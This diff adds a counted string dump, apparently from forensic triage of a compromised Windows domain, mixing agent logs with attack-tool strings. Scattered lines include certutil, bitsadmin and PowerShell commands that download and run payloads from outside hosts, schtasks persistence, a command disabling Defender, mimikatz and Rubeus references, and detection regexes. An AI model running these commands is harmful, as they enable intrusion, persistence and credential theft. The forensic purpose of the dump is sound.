@@ -1,0 +1,1200 @@
+   1457 adm.r.cruz
+    141 MiniDumpWriteDump
+    133 bitsadmin
+    129 FromBase64String
+    116 Treasury
+    113 svc_settle
+    108 c!microsoft-w..-deployment_31bf3856ad364e35_10.0.26100.1742_99115627f4036a67
+    105 schtasks.exe
+    104 certutil
+     91 Win32_Process
+     80 D149.24264469911472
+     78 schtasks
+     72 @.7699115044247788
+     69 $4012899119
+     63 @404019911684.8586
+     63 @40128991199.999971
+     50 adm.r.cruz0
+     47 @49902324999.99911
+     42 @674699911439.47369
+     42 @40128991199.99997M
+     38 DownloadString
+     33 certutil.exe
+     32 MiniDumpWriteDum
+     31  bitsadmin
+     29 Rubeus
+     28 bitsadmin.exe
+     25 D101053080739.999911
+     24 certutil	
+     24 05":4012899119
+     23 mimikatz
+     23 ForceLogsInMiniDump
+     22 procdump
+     22 bitsadmin	
+     19 MiniDumpNormal
+     18 \certutil.exe
+     18 Certify.exe0^l
+     18 Certify.exe0^
+     17 MiniDumpWithFullMemory
+     17 CORP.MIZANCHAIN.COMsvc_settle
+     16 schtasks	
+     16 D1799111897646.0042qq:
+     16 #0>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM
+     15 start_time_procdump_a
+     15 adm.r.cruz@corp.mizanchain.com
+     14 Rubeus.Asn1
+     14 rclone.exe
+     14 /c schtasks /create /sc onstart /tn "
+     14 CORP.MIZANCHAIN.COMsvc_settle0&
+     14 CORP.MIZANCHAIN.COMsvc_settle0
+     14 149.24264469911472}},"source_lag_timeb
+     13 [{"version":"1","timestampUTC":"2026-12-06T23:11:22.4248847Z","status":{"name":"RunCommand_34","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"=== LDP_FQDN_SSL\nERR: Exception calling \"Bind\" with \"
+     13 Rubeus.Helpers+<Split>d__0
+     13 Rubeus.exe
+     13 P.agenticir.si/control
+     13 8404019911684.85
+     13 @1799111897646.004"
+     12 sekurlsa
+     12 Rubeus.lib.Interop
+     12 Rubeus.Commands
+     12 ntdsutil_shadowcopy_access
+     12 MiniDump5
+     12 MiniDump
+     12 invoke-mimikatz
+     12 (?i)(?:\b(?:cat|tac|xxd|hexdump|strings|grep|awk|sed|tar|zip|unzip|7z|gzip|scp|rsync|curl|wget|nc|ncat|socat|ssh|sftp|ftp|base64|openssl|gpg|certutil|powershell|pwsh|iex|invoke-expression
+     12 D25532899111.365505
+     12 bitsadmin /transfer
+     12 3728e933284ce638d06fcf1cbe921096e102508bd370d6d23137d3271ee57338
+     12 _010.02.4359911
+     12 $4012899119ih
+     11 schtasks /
+     11 rclone
+     11 MiniDumpWithThreadInfo
+     11 MiniDumpf3
+     11 gpo_schtasks
+     11 D1.7699115044247788
+     11 adm.r.cruz@corp.mizanchain.com1$
+     11 @799111897646.0042U
+     11 $4012899119i
+     10 RuntimeAndAgent/Plugins/Microsoft.Azure.AzureDefenderForServers.MDE.Windows/1.0.21.0/Bootstrap-2026.12.06T23.10.02.4359911Z.logPK
+     10 Rubeus.Kerberos.P	4
+     10 name example: ROOT\cimv2\Win32_Process.
+     10 MiniDumpWriteDump	
+     10 C_6712AFFCD639911A45E9ECF00AE5E5ACB9111263901FCCB409FA48F9C0CF54D4
+     10 49902324999.999115,"p99":1436716686577.9749,"p999B
+     10 ":2329088139600,"min":13131013800,"p75":25196490207300,"p95":25196490207300,"p99":25196490207300,"p999":25196490207300,"stddev":11365069853640.9}},"received_events_count":{"histogram":{"count":4,"max":4,"mean":4,"median":4,"min":4,"p75":4,"p95":4,"p99":4,"p999":4,"stddev":0}},"source_lag_time":{"histogram":{"count":16,"max":1641097798400,"mean":208231453531.25,"median":473833200,"min":199005900,"p
+     10 102506)
+      9 velociraptor-client.agenticir.si/reader
+      9 schtasks /create
+      9 Rubeus.Ndr.Marshal.INdrStructure.GetAlignment
+      9 IL_F840991A8F3C9A54A819A039BFB44F8F2C4FD3AD24AF98CD35918B23F9305DD5.2801.3044599111.290)
+      9 e66d8213-210c-42e8-9911-e3171f34a171
+      9 D3412400,"p75":1091725500,"p95":40128991199.99997,"p99":1959659935513.
+      9 certutil -setreg CA\ZC
+      9 bitsadmin /addfile 
+      9 adm.r.cruz@mizanchain.com
+      9 A6905279627659399113263569398956308152294913554433653942643ParamRef
+      9 7d21640a560b4caa49fe7da779d4e41e8ad29b53fde8a6c7e317d42663c53cb84c3a7b340dee17f095126adf25c5a4ebea5a9aaff76f3555f7c188299116f89c
+      9 <674699911439.473*
+      9 1025006*
+      9 061025083035Z
+      8 WMI|Win32_Processor
+      8  velociraptor-client.agenticir.si0Y0
+      8  velociraptor-client.agenticir.si
+      8 ^%s*"?certutil
+      8 Rubeus.Win32.Rpc
+      8 Rubeus.Domai	
+      8 \rclone\
+      8 P9844BBFC96404D65D55FCDEE9A5600B03E3ADA7C6190D9FBE82C292C1309911.2724.215291454.72M
+      8 @MiniDumpWriteDump
+      8 ,MiniDumpWithMD0ThreadData
+      8 MiniDumpReadDumpStream
+      8 {"log.level":"info","@timestamp":"2026-12-07T02:28:07.997Z","message":"Non-zero metrics in the last 30s","component.id":"log-default","component.type":"log","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"log-default","log.logger":"monitoring","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/monitoring/r
+      8 {"log.level":"info","@timestamp":"2026-12-07T00:56:07.307Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/monitoring/report/log.(*Repor
+      8 IoRetryAsMiniDump():
+      8 D1799111897646.0042U
+      8 certutil.exe,CertUr
+      8  certutil -dsT
+      8 apsdk::ap_MiniDumpLogSettings
+      8 ANY,rclone,rclonIbTRsync for cloud storag.#
+      8 ANY,ProcDump,procdump6
+      8 ANY,mimikatz
+      8 9278114100,"p999":121036500945,"stddev":24256081682.388527}},"received_events_count":{"histogram":{"count":1402,"max":512,"mean":7.142578125,"median":1,"min":1,"p75":6,"p95":24,"p99":50.75,"p999":512,"stddev":28.143451995593423}},"source_lag_time":{"histogram":{"count":9773,"max":1647154102700,"mean":108964958961.42578,"median":1373049500,"min":104930200,"p75":1889456800,"p95":1641440305350,"p99":
+      8 <674699911439.473}S$9042528569=
+      8 4.agenticir.si/
+      8 3728E933284CE638D06FCF1CBE921096E102508BD370D6D23137D3271EE57338
+      8 <061025083035Z
+      7 Y https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s","time":"2026-12-07T03:26:42Z"}
+      7 WLANAPI":"ea6e1609-01b5-52b4-85ae-3169911ad30
+      7 Win32_ProcessTrace
+      7 Tean":674699911439.47369
+      7 start /c "bitsadmin /transfer 
+      7 schtasks.exe /create /TN '
+      7 schtasks.ex
+      7 Rubeus.Utilities.Text
+      7 Rubeus.Ndr.Marshal.INdrStructure
+      7 Receiver C.7a42d7d0dfa61bb4: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s
+      7 p99911009245670
+      7 mimikatz5
+      7 L":1799111897646.0042
+      7 (ipconfig|curl|ping|wget|bitsadmin|certutil|schtasks|mshta|rundll32|regsvr32|msbuild|installutil|msiexec|sqltoolsps)
+      7 https://velociraptor-client.agenticir.si/reader
+      7 H":1799111897646.004"
+      7 D49902324999.999115
+      7 D1799111897646.00421
+      7 \CorpData)\u000d\u000a== PSReadLine history capture\u000d\u000a== Result\u000d\u000a\u000d\u000a\u000d\u000aComputer          : ca01\u000d\u000aRole              : server\u000d\u000aAuditSubcats      : 40\u000d\u000aProcessCreation   : Success\u000d\u000aCmdLineIn4688     : 1\u000d\u000aScriptBlockLog    : 1\u000d\u000aSysmon            : Running\u000d\u000aIISLogFields      : n\/a\u000d\u000aData
+      7 certutilB
+      7 Certify.exe0T
+      7 CD_49844BBFC96404D65D55FCDEE9A5600B03E3ADA7C6190D9FBE82C292C1309911.2797.3030902297.954
+      7 bitsadmin /transfer myjob /download /priority High 
+      7 \bitsadmin.exe
+      7 bitsadmin}
+      7 ARTEX-marker
+      7 AMiniDumpAttack
+      7 adm.r.cruz@S
+      7 @99729610250.39062
+      7 <9911b3995b0d6251
+      7 95":3,"p99":250,"p999":250,"stddev":25.38785889950914}},"source_lag_time":{"histogram":{"count":374,"max":1665999443500,"mean":257210715712.03207,"median":25617640250,"min":244574100,"p75":34013032725,"p95":1643261573700,"p99":1664705233775,"p999":1665999443500,"stddev":576489109653.3801}}}},"winlog-windows_powershell_operational-4ad4c335-c86a-4376-8726-5deb14c335ab":{"events_pipeline_published_to
+      7 @799111897646.0042qq:
+      7 @674699911439.4736
+      7 201420152016201720182019202020212022202320242025202620272028202920302031203220332034203520362037201320122011201020092008200720062005200420032002200120001999199819971996199519941993199219911990198919881987198619851984198319821981198019791978197719761975197419731972197119701969196819671966196519641963196219611960195919581957195619551954195319521951195010001024139400009999comom
+      7 10250-&
+      7 061025083600Z
+      6 Z@MiniDumpWriteDump	
+      6 YxConvertFromBase64String
+      6 %windir%\PSEXESVC.exe
+      6 velociraptor-client.agenticir.sis-@
+      6 u97,"p99":725207212545,"p999":725271630100,"stddev":151711480195.35352}},"received_events_count":{"histogram":{"count":287,"max":250,"mean":2.0696864111498257,"median":1,"min":1,"p75":1,"p95":3,"p99":3,"p999":250,"stddev":14.669958669270715}},"source_lag_time":{"histogram":{"count":594,"max":1665999443500,"mean":162470575383.67004,"median":1821638300,"min":58346400,"p75":30473424350,"p95":16431965
+      6 "Tadm.r.cruz
+      6 Tadm.r.cruz
+      6 stddev":404019911684.8586}},"received_events_
+      6 Sender: Connected to https://velociraptor-client.agenticir.si/contro
+      6 schtasks /query
+      6 schtasks /create /tn "%s_2" /tr "%s" /sc DAILY /mo 1 /f >nul 2>&1s
+      6 schoolsdataarchive\rclone.exe
+      6 Rubeus.Utilities	
+      6 Qvelociraptor-client.agenticir.si/reader
+      6 "p999":11009245670,"stddev":1690692806.8767452}},"events_pipeline_published_total":44,"events_pipeline_total":44,"received_events_count":{"histogram":{"count":12500,"max":512,"mean":6.158203125,"median":3,"min":1,"p75":9,"p95":14,"p99":33.75,"p999":503.27500000000794,"stddev":17.493312647873193}},"received_events_total":44,"source_lag_time":{"histogram":{"count":81953,"max":1653837995100,"mean":12
+      6 MiniDumpType
+      6 (MiniDumpOnl
+      6 \mimikatzwdigestdowngrade	%
+      6 l(*Win32_Process).getUsername
+      6 {"log.level":"info","@timestamp":"2026-12-06T20:24:07.522Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","log.logger":"monitoring","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/mon
+      6 l'J= "winmgmts:Win32_Process"
+      6 L5":40128991199.999971
+      6 Invoke-WebRequest -Uri '' -OutFile ''
+      6 ::FromBase64String[%"%'%( ]+([%w+/=]+)
+      6 FromBase64StringV
+      6 FromBase64Stringget_TotalMilliseconds
+      6 f!ntds.dit4
+      6           Example: "Microsoft.Management.Infrastructure.CimInstance#Win32_Process"
+      6 <DownloadStringTaskAsync>b__219_1
+      6 D49902324999.9991151
+      6 D399110152636.26935
+      6 comsvcs.dll
+      6 cmd /c powershell.exe -windowstyle hidden (new-object System.Net.WebClient).DownloadFile('%s', '%s');%scmd /c certutil.exe -urlcache -split -f %s %s&&%screateobject("adodb.stream"):set web=createobject("microsoft.xmlhttp")web.open "get",.arguments(0),0:web.send:if web.status
+      6 CInvoke-WebRequest -Uri ""https://mindfree.co.za/1/Recrypted.pif"" -OutFile $TempFile; Start-Process $TempFile;
+      6 chiselclientc
+      6 certutil_urlcache
+      6 &certutil-f-decode
+      6 certutil.exe|c65a759b38ee0957
+      6 certutil1
+      6 certutil -
+      6 CD_C955FE3691938CB4E504845F7B7CF5F1DDE17A84F886B06E297A90849911ACC8.628.3668400993.261
+      6 CD_6712AFFCD639911A45E9ECF00AE5E5ACB9111263901FCCB409FA48F9C0CF54D4.713.4164981291.268
+      6 CD_49844BBFC96404D65D55FCDEE9A5600B03E3ADA7C6190D9FBE82C292C1309911.2724.215291454.720
+      6 	"!c-b6c6-4bc5-828d-28b152c871d6::winlog-system_security-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"batch_read_period":{"histogram":{"count":13350,"max":11009351500,"mean":2671463107.421875,"median":2002488300,"min":89530600,"p75":3003245675,"p95":6003000675,"p99":9004044150,"p999":11009245670,"stddev":1671279915.651225}},"events_pipeline_published_total":66,"events_pipeline_total":66,"received_event
+      6 bitsadmin_change_to_no_proxy.bat
+      6  bitsadmin	
+      6 b[!66803625,"p95":19539504125,"p99":20024110225,"p999":21005157592.500004,"stddev":4733389483.413458}}}},"winlog-windows_sysmon_operational-4ad4c335-c86a-4376-8726-5deb14c335ab":{"winlog-windows_sysmon_operational-4ad4c335-c86a-4376-8726-5deb14c335ab::winlog-windows_sysmon_operational-4ad4c335-c86a-4376-8726-5deb14c335ab":{"batch_read_period":{"histogram":{"count":1948,"max":121036554400,"mean":19
+      6 9911-(
+      6 75,@.7699115044247788=,1#m
+      6 <74699911439.47369
+      6 [69.164.196.21159.89.120.9951.254.25.115167.99.39.23AppleWebKit/c bitsadmin /transfer/d
+      6 4MiniDumpOnly
+      6  309599117i645":16432409828	
+      6 |1025094648,"rss":164614144},"run
+      6 #0>	Client: adm.r.cruz @V
+      6 @0.991160935469109N2
+      6 061025083246Z
+      6 ;<03ff99112aa3f07c6`
+      6 $HForceLogsInMiniDump
+      5 (Zperational-4ad4c335-c86a-4376-8726-5deb14c335ab":{"winlog-windows_powershell_operational-4ad4c335-c86a-4376-8726-5deb14c335ab::winlog-windows_powershell_operational-4ad4c335-c86a-4376-8726-5deb14c335ab":{"batch_read_period":{"histogram":{"count":670,"max":4668459289200,"mean":50091763940.44776,"median":1014440450,"min":3412400,"p75":1090237425,"p95":49902324999.999115,"p99":1436716686577.9749,"p
+      5 |Yyschtasks /create /f /sc ONLOGON /RL HIGHEST /tn MSASCui /tr "'s
+      5 w= Shell("cmd /c certutil.exe -urlcache -split -f ""http://3.110.216.64/pray/rlx/loader/uploads/
+      5 \windows\ntds\ntds.dit
+      5 W^a= Shell("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordapp.com/attachments/1015550142734159955/1016204043674210314/
+      5  vssadmin	/Tschtasks	n
+      5 ViewsOf_Microsoft_Management_Infrastructure_CimInstance_root_cimv2_Win32_Process
+      5 velociraptor/vql/windows.(*Win32_Process).getCmdLine
+      5 _{"uuid":"2a1ce682-ddcf-4df1-b8e8-1ea0b06c9801","first_start":"2026-12-05T13:09:38.3859911Z"}
+      5   together)I('kubeconfig
+      5 tb832f61d1a3d483c96d739f3599112
+      5 T149.24264469911472}},"
+      5 t06414],"cursor":{"eof":false,"offset":10250756},"meta":{"source":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-9.3.8-6fa41f\\logs\\elastic-agent-20261206-6.ndjson","identifier_name":"fingerprint"}}}
+      5 |svchost.exe|explorer.exe|reg.exe|dllhost.exe|notepad.exe|regsvr32.exe|userinit.exe|regedit.exe|secedit.exe|calc.exe|taskmgr.exe|runonce.exe|certutil.exe|find.exe|winver.exe|hh.exe|write.exe|ctfmon.exe|gpscript.exe|net.exe|powercfg.exe|lsass.exe|tcpsvcs.exe|msfeedssync.exe|taskeng.exe|drvinst.exe|mshta.exe|dllhst3g.exe|sdiagnhost.exe|werfault.exe|sfc.exe|upnpcont.exe|wiaacmgr.exe|mmc.exe|mspaint.e
+      5     "start /B powershell -WindowStyle Hidden -ExecutionPolicy Bypass IEX (New-Object Net.WebClient).DownloadString('https://
+      5 = Shell("cmd /c certutil.exe -urlcache -split -f "#-x
+      5 = Shell("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordapp.com/attachments/984522909378809948/984528744188346428/NetflixCrackers_Bsjfstey.jpg"" 
+      5 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://18.193.102.232/12A/loader/uploads/
+      5 (= Shell("cmd /c certutil.exe -urlcache -split -f ""http://18.179.111.240/gt1/load
+      5 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://18.159.59.253/cut/
+      5 = Shell("certutil.exe -urlcache -split -f http://
+      5 SharpServer.exeFromBase64String
+      5 Sender: received 626 bytes in 35.5078msor-client.agenticir.si/control after waiting for limiter for 0sd34a7fd0fe92a3f76e62a3c1f6753a6a982a4e6f03: Sending response part 279 1.1 kB (13 rows).q
+      5 ="Select * From Win32_Process"=
+      5 schtasksP
+      5 schtasks.exe /delete /tn uac /fyour personal information are encrypted by 7ev3nbcdedit /set {current} recoveryenabled offb
+      5 schtasks.exe /create /tn "s
+      5 schtasks.exe /Create /TN "%hs" /TR "\"%s\" -run" /SC MINUTE /MO 5 /F s
+      5 schtasks /create /tn "update-systask" /tr "\"cmd.exe\" \"/c 
+      5 schtasks /create /tn "MicrosoftEdgeUpdateSecurityCores" /tr/sc minute /mo 1 /ru "SYSTEM" /FF 
+      5 schtasks /create /tn "
+      5 schtasks /create /sc onlogon /tns
+      5 schtasks /Create /SC ONLOGON /RL HIGHEST /F /TN "SysCore" /TRreg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender" /v DisableAntiSpyware /t REG_DWORD /d 1 /fZf
+      5 schtasks /create /sc minute /mo 60 /tn "Updater" /tr "\"Update\seupd.exe\"" /ru "System"download_quiet\aaaa.txt
+      5 schtasks /change /tn "\microsoft\windows\diskcleanup\silentcleanup" /disable
+      5 schtasks /change /tn "\microsoft\windows\certificateservicesclient\aikcertenrolltask" /disable
+      5 schtasks /change /tn "
+      5 @schtasks
+      5 * %scausedummypatch%016xunset_dot_Basichttp2burstBLANKCOLONCOMMASPACETIMESATAN2COUNTGROUPSTARTRANGEacoshasinhatanhclampdeltaderivflooriratelog10roundatan2smhdw boolEVAL  by (right_gsum_info%016dadmin/read3.1.03.2.0QueryrulesRulesAdmincaddy1e+00steps3.7.310000flagsGAUGE3.0.01m30salertAlertinfoshintsparamHTTP kindsunitsstealneo4jredisstaleimageppc64s390xPATCHQUERYmountreadylocalwiredfat32swiftaheadA
+      5 .Run "cmd /c bitsadmin /Transfer myDownloadJob ""http://foreground.me/m/
+      5 .run "cmd /c bitsadmin /transfer /download /priority high ""http://
+      5 .run("certutil -encodehex ".
+      5 !Rubeus!MTBQrLMSIL/Cryptolocker.SU59|=
+      5 Rubeus!MSR
+      5 R&399119
+      5 R_047A99119274A40492679B3B544E38CE355502E2EAB9697E723DFB904A0AB1E2.754.1822744511.520
+      5 :\programData\rclone.exe
+      5 (procdump\x.
+      5 procdump.exe
+      5 powershell -NoProfile -ep Bypass -c " $response = Invoke-WebRequest -Urip
+      5 \physicaldrive0schtasks.exe /
+      5 Pfor %s: %wkube-system&
+      5 Pcertutil -urlcache
+      5 P399110152636.26935}},
+      5 objws.Run CommandMoveTo, 0, Trueobjws.Run cermoveComand, 0, Trueobjws.Run certutilComand & AllUsersProfile & 
+      5 OA2B7733DF2BD3EF26A98D0C67C53F3AE08EF07915BF46D535095C4431D97FF1.287.849991193.96	V
+      5 Ntfs has detected500945,"stddev":24499042967.58393}},"events_pipeline_published_total":30,"events_pipeline_total":30,"received_events_count":{"histogram":{"count":1378,"max":512,"mean":7.21875,"median":1,"min":1,"p75":6,"p95":24,"p99":50.75,"p999":512,"stddev":28.16242301920238}},"received_events_total":30,"source_lag_time":{"histogram":{"count":9722,"max":1647154102700,"mean":110567744573.73047,"
+      5 \ntds.dit
+      5 ntds.dit
+      5 New-Service
+      5 + net use Z: \\10.10.1.10\SYSVOL /user:corp.mizanchain.com\svc_settle ' ...
+      5 mtlsaltsfipsDisk^lw$19701971197219731974197519761977197819791980198119821983198419851986198719881989199019911992199319951997199819992000200120022003200420052007200820092010201120122013201420152016201720182019202020212022202320242026202720282029203020312032203320342035203620372038203920402041204220432044204520462047204820492050205120522053205420552056205720582059206020612062206320642065206620672068
+      5 mtlsaltsfipsDisk^lw$1970197119721973197419751976197719781979198019811982198319841985198619871988198919901991199219931995199719981999200020012002200320042005200720082009201020112012201320142015201620172018201
+      5 @MiniDumpWriteDump:H
+      5 MiniDumpWriteDum&\f
+      5 MiniDumpWriteDum&
+      5 MiniDumpWithUnloadedModules
+      5 MiniDumpWithThre
+      5 MiniDumpWithProcessThreadData
+      5 MiniDumpWithPrivateReadWriteMemory
+      5 MiniDumpWithoutOptionalData
+      5 MiniDumpWithHandleData
+      5 MiniDumpWithFullMemoryInfo
+      5 MiniDumpWithDataSegs
+      5 MiniDumpWithCodeSegs
+      5 MiniDumpScanMemory
+      5 MiniDumpm
+      5 MiniDumpFilterModulePaths
+      5 MiniDumpFilterMemory
+      5 MiniDumpAuxiliary
+      5 MinerManagerschtasks.exe /CREATE /RL HIGHEST /SC ONLOGON /TRoutdated_core.exeAnalDestroyer.dll
+      5 mimikatz # privilege::debug
+      5 -mimikatz
+      5 M@49902324999.99911
+      5 {"log.level":"info","@timestamp":"2026-12-07T03:27:38.719Z","message":"Non-zero metrics in the last 30s","resource":{"service.instance.id":"f7aa9db1-be79-4358-8899-cc3a0b0828db","service.name":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-9.3.8-6fa41f\\components\\elastic-otel-collector.exe","service.version":"9.3.8"},"service.name":"filebeat","monitoring":{"dataset":{"filestream-monitor
+      5 {"log.level":"info","@timestamp":"2026-12-07T03:23:38.723Z","message":"Non-zero metrics in the last 30s","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/monitoring/report/log.(*Reporter).logSnapshot"},"resource":{"service.instance.id":"f7aa9db1-be79-4358-8899-cc3a0b0828db","service.name":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-
+      5 {"log.level":"info","@timestamp":"2026-12-07T02:47:38.751Z","message":"Non-zero metrics in the last 30s","log.logger":"monitoring","resource":{"service.instance.id":"f7aa9db1-be79-4358-8899-cc3a0b0828db","service.name":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-9.3.8-6fa41f\\components\\elastic-otel-collector.exe","service.version":"9.3.8"},"otelcol.component.id":"filebeatreceiver/_ag
+      5 {"log.level":"info","@timestamp":"2026-12-07T01:03:08.064Z","message":"Non-zero metrics in the last 30s","component.id":"log-default","component.type":"log","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"log-default","service.name":"filebeat","monitoring":{"ecs.version":"1.6.0","metrics":{"beat":{"cpu":{"system":{"ticks":3062},"total":{"ticks":4843,"time":
+      5 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s",
+      5 _L-client.agenticir.si
+      5 .js;schtasks/delete/tn"+
+      5 istogram":{"count":97,"max":250,"mean":3.8969072164948453,"median":1,"min":1,"p75":1,"p95":3,"p99":250,"p999":250,"stddev":25.126682960953264}},"source_lag_time":{"histogram":{"count":378,"max":1665999443500,"mean":254501874920.63492,"median":25617622750,"min":244574100,"p75":34010463975,"p95":1643261573700,"p99":1664703943347,"p999":1665999443500,"stddev":574028708868.4589}}}},"winlog-windows_pow
+      5 (?i)(?:powershell\s+[^\n]*(?:iex|invoke-expression|downloadstring|downloadfile|webclient|bitstransfer|start-bitstransfer)|certutil\s+[^\n]*-(?:urlcache|decode)|bitsadmin\s+[^\n]*/transfer|mshta\s+(?:vbscript|javascript|http)|regsvr32\s+[^\n]*/[siu][^\n]*(?:http|\\\\)|rundll32\s+[^\n]*(?:javascript|http|shell32)|wmic\s+[^\n]*(?:process\s+call\s+create|os\s+get))
+      5  = Invoke-WebRequestWithRootCaVerification "2M
+      5 Invoke-WebRequestStart-
+      5 Infrastructure.CimInstance#Win32_Process"Q
+      5 (?i)(?:FromBase64String\(\s*['"]+|\s+-enc\s+|\s+-e\s+|\s+-encodedcommand\s+)([A-Za-z0-9+/]{32,}(==|=)?)
+      5 (?:(?i)FromBase64String\(['"]?)(\$[\w_]+|[-A-Za-z0-9+/]*={0,3})(?:['"]?\))
+      5 (?i)(?:FromBase64String\(\$)([\w_]+)
+      5 HMiniDumpWithFullMem
+      5 \harddiskvolumeshadowcopy.+\certutil.exe$
+      5 	H3199118322039b83
+      5 h010.02.4359911
+      5 .Get("Win32_Process").
+      5 GetObject("winmgmts:Win32_Process")chr(
+      5 getLoggerschtasks/deleteregistroKey
+      5 FromBase64StringToInteger
+      5 ff&for%fin(*.lnk)do(certutil-decode%f
+      5 Failed to read settings for MiniDumpDir
+      5 exe.3980_vni/moc.makcilctsuj//:ptthdoyff.run"certutil.exe-urlcache-split-f"+jefraciixazyotp+""+fjwvto
+      5           Example: "root/cimv2/Win32_Process"
+      5       example: kube-system
+      5 E token found - run `rclone config reconnect`oauth2/google:
+      5 _environ("systemdrive")schtasks /create /sc minute /tn ""googleupdatetasksmachinecore""\""sc\""r\""i\""p\""t:http://80.255.3.109/microsoft.js("hkey_local_machine\software\microsoft\windows nt\currentversion\currentversion")filecopy 
+      5 EMiniDumpWriteDump.B
+      5 [ed to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 596.3
+      5 ed to https://velociraptor-client.agenticir.si/control after2
+      5  Dprocdump\arm64\dbgBNU
+      5 \documents\rclone.exe
+      5 d":{"histogram":{"count":485,"max":4668459289200,"mean":50346583654.639175,"median":1014546000,"min":3412400,"p75":1091725500,"p95":40128991199.99997,"p99":1959659935513.997,"p999":4668459289200,"stddev":327673921890.7534}},"received_events_count":{"histogram":{"count":486,"max":512,"mean":104.98148148148148,"median":24,"min":1,"p75":123.5,"p95":512,"p99":512,"p999":512,"stddev":159.0351621014563}
+      5 d5601e931f11acf1dd71b162a9cf130afcc0d41111991163047306076d77daf113598741f7fff74f2ac66ae3b76dba7e079b64de39393555ff8e1a38e3dccf59
+      5 d4219911144440.7256}}}},"winlog-windows_powershell_operational-4ad4c335-c86a-4376-8726-5deb14c335ab":{
+      5 D149.24264469911472jK
+      5 /c schtasks / /tn "Mic
+      5 /c schtasks /create /f /sc onlogon /ru system /rl highest /tn/
+      5 /c schtasks /create /f /sc onlogon /delay 0000:00 /tn "/
+      5 = CreateProcessA(0&, Chr(112) + "ower" + "shell.exe " + Chr(150) + "WindowStyle Hidden" + "  IEX (New-Object Net.WebClient).DownloadString('https://filebin.net/ebcszbdnuj5mwwfw/book.ps1')
+      5 -client.agenticir.si/control after2
+      5 chisel
+      5 Cf= Shell("cmd /c certutil.exe -urlcache -split -f ""http://195.123.226.74/b1/
+      5 certutil -v -store -silent My
+      5 certutil.exe -urlcache -split -f httpblackmoon runtime error
+      5 \certutil.exe	2xsysio
+      5 ,certutil.exe
+      5 && certutil -decode
+      5 certutil>/
+      5 cermoveComand = "cmd.exe /c copy %windir%\\system32\\certutil.exe certutilComand = "cmd.exe /c 
+      5 CD_9C89CD12D6BC26922A4DCAAA9B4707FCF99911A5CC1919F958629CE9DE116F55.2729.3099123184.1579
+      5 CD_175CBCDF1FE1A3D1006BEE5BB1EEB6A6DED276EE5BB03CA516D694240172D5A8.1182.3097299113.580
+      5 c:\certutil\
+      5 C_C955FE3691938CB4E504845F7B7CF5F1DDE17A84F886B06E297A90849911ACC8
+      5 /c bitsadmin /transfer 
+      5 blue-team/preventing-mimikatz-attacks-ed283e7ebdd5I-
+      5 `blog.gentilkiwi.com/mimikatzkelloworld.dll
+      5 bitsadmin /
+      5 :beatreceiver/_agent-component/http/metrics-monitoring","monitoring":{"ecs.version":"1.6.0","metrics":{"beat":{"cpu":{"system":{"ticks":4515,"time":{"ms":15}},"total":{"ticks":9781,"time":{"ms":31},"value":9781.25},"user":{"ticks":5265,"time":{"ms":15}}},"info":{"ephemeral_id":"","uptime":{"ms":5701847},"version":"9.3.8"},"memstats":{"gc_next":63788258,"memory_alloc":29911952,"memory_total":103568
+      5 Ax61f47299114742154d987bd74f598ac
+      5 agenticir.si/reader after waiting for limiter for 0s
+      5 adm.r.cruzZ
+      5 <99115627f4036a67
+      5 95":1641440370075,"p99":1647143983000,"p999":1647154102240,"stddev":405286051846.8595}}}},"winlog-windows_windows_defender-4ad4c335-c86a-4376-8726-5deb14c335ab":{"winlog-windows_windows_defender-4ad4c335-c86a-4376-8726-5deb14c335ab::winlog-windows_windows_defender-4ad4c335-c86a-4376-8726-5deb14c335ab":{"batch_read_period":{"histogram":{"count":38,"max":1409462914300,"mean":674699911439.4736,"media
+      5 9379911&m	
+      5 <9.24264469911472
+      5 91d2991186bd0
+      5 900,"stddev":151113171492.31296}},"received_events_count":{"histogram":{"count":211,"max":250,"mean":2.4028436018957344,"median":1,"min":1,"p75":1,"p95":3,"p99":3,"p999":250,"stddev":17.09532214692944}},"source_lag_time":{"histogram":{"count":507,"max":1665999443500,"mean":190107758697.43588,"median":2000400800,"min":58346400,"p75":30636681300,"p95":1643224697640,"p99":1664560158860,"p999":1665999
+      5 ":8,"p95":17.5,"p99":47.75,"p999":512,"stddev":36.25239118384649}},"received_events_total":60,"source_lag_time":{"histogram":{"count":28735,"max":1653837995100,"mean":23529441837.304688,"median":1353009750,"min":69694100,"p75":1859940225,"p95":20491976975,"p99":1639941923375,"p999":1653780776652.5,"stddev":176682744059.62714}}}},"winlog-system_system-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"winlog-
+      5 )8MiniDumpWithUnl2
+      5 8kubeconfig_file
+      5 8c9911d86ae4b748
